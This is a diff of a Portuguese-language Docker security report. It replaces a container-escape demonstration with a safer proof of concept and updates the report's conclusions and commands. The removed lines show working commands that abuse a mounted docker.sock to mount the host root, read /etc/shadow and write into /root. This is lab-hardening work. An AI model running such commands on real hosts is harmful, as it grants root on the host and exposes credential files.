@@ -137,25 +137,15 @@ uid=1000(node) gid=1000(node) groups=1000(node)        ← CORRIGIDO
 
 ---
 
-## 5. Demonstração da FUGA DE CONTAINER (container escape)
+## 5. Evidência histórica de abuso do Docker socket
+
+> O comando e a saída desta seção registram uma execução histórica mais invasiva. Não repita o comando ao vivo. A PoC atual em `security/docker-security/vulneravel/escape-poc.js` consulta o daemon e inicia somente um container descartável sem rede e sem mounts do host.
 
 **Vetor:** Docker socket montado dentro do container (falha V8). Cenário: um
 atacante obteve execução de comandos no container do backend (ex.: via RCE na
 aplicação). Como o container enxerga `/var/run/docker.sock`, ele fala direto
 com o daemon Docker do host e cria um novo container montando a raiz `/` do
 host — passando a ter **root no host**.
-
-Comando usado (equivalente ao `escape-poc.sh`):
-
-```bash
-docker run --rm -v /var/run/docker.sock:/var/run/docker.sock docker:cli sh -c '
-  docker run --rm -v /:/host alpine sh -c "
-    cat /host/etc/hostname
-    head -n 3 /host/etc/shadow
-    echo FUGA_CONFIRMADA > /host/root/fuga_prova.txt
-    cat /host/root/fuga_prova.txt
-  "'
-```
 
 **Saída real** (arquivo [`scans/demo-escape.txt`](security/docker-security/scans/demo-escape.txt)):
 
@@ -237,8 +227,9 @@ e semântica corretas).
   (18 CRITICAL / 217 HIGH) + 26 em bibliotecas.
 - **Redução de ~90%** da superfície de CVEs apenas migrando para imagens base
   `slim`/`alpine` fixadas (480 → 25 no Node; 235 → 26 no Postgres).
-- **Fuga de container comprovada** na prática via `docker.sock`: leitura de
-  `/etc/shadow` e escrita em `/root` do host a partir de um container.
+- **Evidência histórica** de acesso a arquivos da VM Linux via `docker.sock`
+  está preservada em `scans/demo-escape.txt`. A PoC atual demonstra controle
+  do daemon sem montar nem ler arquivos do host.
 - **Container como root comprovado** (`uid=0`) e corrigido para `uid=1000`.
 - **Correções aplicadas** no `docker-compose.yml` real e materializadas em um
   conjunto "antes × depois" (`vulneravel/` × `seguro/`) para o backend.
@@ -269,12 +260,11 @@ docker run --rm -v /var/run/docker.sock:/var/run/docker.sock \
 docker run --rm node:latest id
 docker run --rm --user node node:22-slim id
 
-# Fuga de container (somente em laboratório!)
-docker run --rm -v /var/run/docker.sock:/var/run/docker.sock docker:cli \
-  sh -c 'docker run --rm -v /:/host alpine cat /host/etc/shadow'
+# PoC atual e controlada, conforme security/docker-security/README.md
+docker exec lab-vuln-backend node /escape-poc.js
 
 # Subir a versão endurecida (crie antes um .env com POSTGRES_PASSWORD e JWT_SECRET)
-docker compose -f security/docker-security/seguro/docker-compose.secure.yml up -d --build
+docker compose --env-file security/docker-security/seguro/.env -f security/docker-security/seguro/docker-compose.secure.yml up -d --build
 ```
 
 ---
@@ -287,7 +277,7 @@ docker-compose.yml                         ← endurecido (projeto real)
 RELATORIO-SEGURANCA-DOCKER.md              ← este relatório
 security/docker-security/
 ├── README.md
-├── vulneravel/{Dockerfile.backend.vuln, docker-compose.vuln.yml, escape-poc.sh}
+├── vulneravel/{Dockerfile.backend.vuln, docker-compose.vuln.yml, escape-poc.js}
 ├── seguro/{Dockerfile.backend, .dockerignore, docker-compose.secure.yml}
 └── scans/{trivy-*.txt, demo-escape.txt}   ← evidências reais
 ```
